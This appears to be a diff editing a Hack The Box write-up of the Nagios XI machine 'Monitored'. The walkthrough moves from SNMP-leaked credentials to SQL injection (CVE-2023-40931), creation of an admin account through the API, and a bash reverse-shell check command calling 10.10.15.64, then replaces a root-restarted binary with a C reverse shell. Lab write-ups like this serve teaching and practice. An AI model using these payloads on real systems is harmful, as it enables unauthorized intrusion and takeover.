@@ -5,7 +5,10 @@ os: Linux
 thumbnail: https://labs.hackthebox.com/storage/avatars/d4988810825d26acb2e84ca0ac9feaf4.png
 active: false
 ---
-Starting off with an nmap to see what's open:
+
+Monitored is a Medium Linux box running Nagios XI. SNMP leaks a service account, which bootstraps a Nagios API token and then an admin API key through a SQL injection (CVE-2023-40931). The admin API creates a privileged user for code execution, and a writable `nagios` binary that root restarts through a `sudo` script gives the last step.
+
+Starting with an nmap to see what's open:
 ```bash
 PORT     STATE SERVICE    VERSION
 22/tcp   open  ssh        OpenSSH 8.4p1 Debian 5+deb11u3 (protocol 2.0)
@@ -30,10 +33,10 @@ PORT     STATE SERVICE    VERSION
 Service Info: Hosts: nagios.monitored.htb, 127.0.0.1; OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
-If we navigate to [http://monitored.htb/](http://monitored.htb/) we won't find anything too interesting. We can also visit [http://nagios.monitored.htb/](http://nagios.monitored.htb/), Nagios is a log and monitoring solution. We don't have credentials to sign in though.
-![](/images/htb/monitored/nagiosLogin.png)
+[http://monitored.htb/](http://monitored.htb/) has nothing much. [http://nagios.monitored.htb/](http://nagios.monitored.htb/) is a Nagios XI monitoring panel, but there are no credentials to sign in yet.
+![The Nagios XI login page](/images/htb/monitored/nagiosLogin.png)
 
-After spending a lot of time researching ldap and nagios, we need to enumerate further. We can nmap scan for UDP ports:
+TCP is a dead end for now, so enumerate further with a UDP scan:
 ```bash
 $ sudo nmap -sU -oA nmap/monitoredUDP monitored.htb
 PORT      STATE         SERVICE
@@ -46,7 +49,7 @@ PORT      STATE         SERVICE
 44190/udp open|filtered unknown
 ```
 
-Here we find a couple of snmp ports, we can run `snmapbulkwalk` to find any public info.
+SNMP is open on 161, so `snmpbulkwalk` with the default `public` community string dumps what it exposes:
 ```bash
 $ snmpbulkwalk -v 2c -c public monitored.htb 1 > snmpwalk.out
 ...
@@ -55,23 +58,23 @@ iso.3.6.1.2.1.25.4.2.1.5.1456 = STRING: "-c /opt/scripts/check_host.sh svc XjH7V
 ...
 ```
 
-After looking through the entire output, we can find some potential user credentials:
+Buried in the output, a process has credentials sitting on its command line:
 user: `svc`
 pass: `XjH7VCehowpR1xZB`
 
 # Enumerate NagiosXI
-If we try to use these credentials on the NagiosXI panel, it'll say that our token has expired.
+Those credentials don't work on the web panel directly; it says the token has expired.
 
-We'll use gobuster to search for directories while poking around:
+gobuster finds an API directory worth a look:
 ```bash
 $ gobuster dir -u https://nagios.monitored.htb/nagiosxi/ -w /usr/share/seclists/Discovery/Web-Content/big.txt -k  -t 4 --delay 1s -o gobuster.out
 api [200]
 ```
 
-We can do some more research on the nagiosxi api. We can authenticate using tokens: [https://www.nagios.org/ncpa/help/2.0/api.html](https://www.nagios.org/ncpa/help/2.0/api.html)
-Couldn't find much in their docs, but I did find this forum post: [https://support.nagios.com/forum/viewtopic.php?t=58783](https://support.nagios.com/forum/viewtopic.php?t=58783)
+The API supports token auth: [https://www.nagios.org/ncpa/help/2.0/api.html](https://www.nagios.org/ncpa/help/2.0/api.html)
+The docs are thin, but this forum post has a working example: [https://support.nagios.com/forum/viewtopic.php?t=58783](https://support.nagios.com/forum/viewtopic.php?t=58783)
 
-Someone responds with a curl command used to authenticate, entering the `svc` creds we get can get our token:
+It's a curl request to the authenticate endpoint. The `svc` credentials return a token:
 ```bash
 $ curl -XPOST -k -L 'https://nagios.monitored.htb/nagiosxi/api/v1/authenticate?pretty=1' -d 'username=svc&password=XjH7VCehowpR1xZB&valid_min=5
 {
@@ -83,15 +86,15 @@ $ curl -XPOST -k -L 'https://nagios.monitored.htb/nagiosxi/api/v1/authenticate?p
 }
 ```
 
-Going back I went to the login site added `?token={auth_token}` as a query parameter and we're in the panel now. In the bottom banner we can see that it's running version `5.11.0`
+Adding `?token={auth_token}` to the login URL drops straight into the panel. The footer shows version `5.11.0`.
 
-If we navigate to the account page, we'll find the API key for `svc`: `2huuT2u2QIPqFuJHnkPEEuibGJaJIcHCFDpDb29qSFVlbdO4HJkjfg2VpDNE3PEK`
-![](/images/htb/monitored/nagiosAccount.png)
+The account page has `svc`'s API key: `2huuT2u2QIPqFuJHnkPEEuibGJaJIcHCFDpDb29qSFVlbdO4HJkjfg2VpDNE3PEK`
+![The Nagios XI account page showing the svc API key](/images/htb/monitored/nagiosAccount.png)
 
-If we do a quick search on `Nagios 5.11.0` we'll quickly find [CVE-2023–40931](https://nvd.nist.gov/vuln/detail/CVE-2023-40931)
-The ID parameter on the endpoint `/nagiosxi/admin/banner_message-ajaxhelper.php` is vulnerable to SQLI.
+A search for `Nagios XI 5.11.0` turns up [CVE-2023–40931](https://nvd.nist.gov/vuln/detail/CVE-2023-40931)
+Its `id` parameter on `/nagiosxi/admin/banner_message-ajaxhelper.php` is vulnerable to SQL injection.
 # Using sqlmap
-To start I ran sqlmap to find what databases were available:
+Point sqlmap at it to list the databases:
 ```bash
 $ sqlmap -u "https://nagios.monitored.htb/nagiosxi/admin/banner_message-ajaxhelper.php" --data="id=3&action=acknowledge_banner_message" --cookie "nagiosxi=busp3tpjtbvc4tngeg8or3sg2t" --dbs
 available databases [2]:
@@ -99,7 +102,7 @@ available databases [2]:
 [*] nagiosxi
 ```
 
-Now we'll target `nagiosxi` and dump the tables:
+Then enumerate the `nagiosxi` database's tables:
 ```bash
 $ sqlmap -u "https://nagios.monitored.htb/nagiosxi/admin/banner_message-ajaxhelper.php" --data="id=3&action=acknowledge_banner_message" --cookie "nagiosxi=busp3tpjtbvc4tngeg8or3sg2t" -D nagiosxi --tables
 Database: nagiosxi
@@ -130,7 +133,7 @@ Database: nagiosxi
 +-----------------------------+
 ```
 
-And then dump `xi_users`:
+And dump `xi_users`:
 ```bash
 $ sqlmap -u "https://nagios.monitored.htb/nagiosxi/admin/banner_message-ajaxhelper.php" --data="id=3&action=acknowledge_banner_message" --cookie "nagiosxi=busp3tpjtbvc4tngeg8or3sg2t" -D nagiosxi -T xi_users --dump
 | username    | api_key                                                          | enabled | api_enabled |
@@ -139,32 +142,31 @@ $ sqlmap -u "https://nagios.monitored.htb/nagiosxi/admin/banner_message-ajaxhelp
 | svc         | 2huuT2u2QIPqFuJHnkPEEuibGJaJIcHCFDpDb29qSFVlbdO4HJkjfg2VpDNE3PEK | 0       | 1           |
 ```
 
-We find an API key for `nagiosadmin`, there was a hash but it wasn't crackable sadly.
+That gives `nagiosadmin`'s API key. There's a password hash too, but it won't crack.
 # Exploiting Admin API
-Now that we have an API key, lets see what we can do. My first thought is being able to make my own elevated account on the site.
-The Nagios docs isn't the best, so I downloaded the 5.11.0 release from their site and looked through the codebase instead: [https://assets.nagios.com/downloads/nagiosxi/versions.php](https://assets.nagios.com/downloads/nagiosxi/versions.php)
+With an admin API key, the obvious move is to create my own admin account through the API.
+The docs are sparse, so I pulled the 5.11.0 release and read the source instead: [https://assets.nagios.com/downloads/nagiosxi/versions.php](https://assets.nagios.com/downloads/nagiosxi/versions.php)
 
-Here we find the file `/nagiosxi/basedir/html/api/includes/utils-system.inc.php`
-On line 112 we find the endpoint `user` which calls the function `api_system_add_user($args)`. In this function it details the args needed to create an account.
+In `/nagiosxi/basedir/html/api/includes/utils-system.inc.php`, the `user` endpoint calls `api_system_add_user($args)`, which spells out exactly the arguments an account needs.
 
-After that we can simply send a post request to create our account, with the `auth_level` of `admin`.
+So POST a new account with `auth_level` set to `admin`:
 ```bash
 $ curl -XPOST "https://nagios.monitored.htb/nagiosxi/api/v1/system/user?apikey=IudGPHd9pEKiee9MkJ7ggPD89q3YndctnPeRQOmS2PQ7QIrbJEomFVG6Eut9CHLL&pretty=1" -d 'username=cinder&email=cinder%40yo.com&name=Cinder&password=12345678&auth_level=admin' --insecure
 ```
 # NagiosXI RCE
-Now we can sign into the panel as an admin.
+Log in as the new admin.
 
-If we navigate to `Configure > Core Config Manager > Commands` we can add our own "check" command with a simple reverse shell payload: `bash -c 'bash -i -p >& /dev/tcp/10.10.15.64/4444 0>&1'`
-![](/images/htb/monitored/nagiosPayload.png)
+Under `Configure > Core Config Manager > Commands`, add a new check command whose body is a reverse shell: `bash -c 'bash -i -p >& /dev/tcp/10.10.15.64/4444 0>&1'`
+![The Core Config Manager command editor holding the reverse-shell payload](/images/htb/monitored/nagiosPayload.png)
 
-Then to get the command to actually run you can make a new service at `Configure > Core Config Manager > Services`, and select "payload" as our check command.
-![](/images/htb/monitored/nagiosRCE.png)
+To actually run it, create a service under `Configure > Core Config Manager > Services` and set its check command to the new one.
+![The service configuration using the payload as its check command](/images/htb/monitored/nagiosRCE.png)
 
-After listening on port 4444 and pressing "Run Check Command", we now have a shell. 
-# Priveledge Escalation
-As usual to begin LPE enumeration, we'll run linpeas.
+With a listener on 4444, hitting "Run Check Command" returns a shell as `nagios`.
+# Privilege Escalation
+Start the privilege-escalation hunt with linpeas.
 
-The first thing that catches my attention is some writeable executables:
+The first thing that stands out is a set of writable service executables:
 ```bash
 ╔══════════╣ Analyzing .service files
 ╚ https://book.hacktricks.xyz/linux-hardening/privilege-escalation#services
@@ -176,7 +178,7 @@ The first thing that catches my attention is some writeable executables:
 /etc/systemd/system/npcd.service is calling this writable executable: /usr/local/nagios/bin/npcd
 ```
 
-If we look at our `sudo -l`, we'll also find that we can run a bunch of files as root:
+`sudo -l` also shows a batch of scripts we can run as root:
 ```bash
 $ sudo -l
 User nagios may run the following commands on localhost:
@@ -189,16 +191,15 @@ User nagios may run the following commands on localhost:
     (root) NOPASSWD: /usr/local/nagiosxi/scripts/backup_xi.sh *
 ```
 
-My idea is that if we can write the `nagios` binary, and then restart it then we can escalate.
-This makes the `manage_services.sh` script seem very promising. Looking at the code we can see how to restart nagios.
+If the `nagios` binary is writable and a `sudo` script can restart it, that's the escalation. `manage_services.sh` is the script that restarts nagios.
 
-Now we just need to craft our own binary to replace this:
+Confirm the target binary first:
 ```bash
 $ file /usr/local/nagios/bin/nagios
 /usr/local/nagios/bin/nagios: ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=b85a64b43ce4caee5faf916c714dc55933e0842d, for GNU/Linux 3.2.0, stripped
 ```
 
-Simple enough, we'll make a C file that will give us a new reverse shell.
+Replace it with a small C program that spawns a reverse shell:
 ```c
 include <stdlib.h>
 
@@ -208,14 +209,14 @@ int main() {
 }
 ```
 
-Compile, move it, and give it execute perms:
+Compile it, overwrite the binary, and make it executable:
 ```bash
 $ gcc exploit.c -o exploit
 $ mv exploit /usr/local/nagios/bin/nagios
 $ chmod +x /usr/local/nagios/bin/nagios
 ```
 
-Now if we listen on 4443 and run `manage_services.sh`, we can get root.
+Then start a listener on 4443 and have root restart the service:
 ```bash
 $ nc -lvnp 4443
 listening on [any] 4443 ...
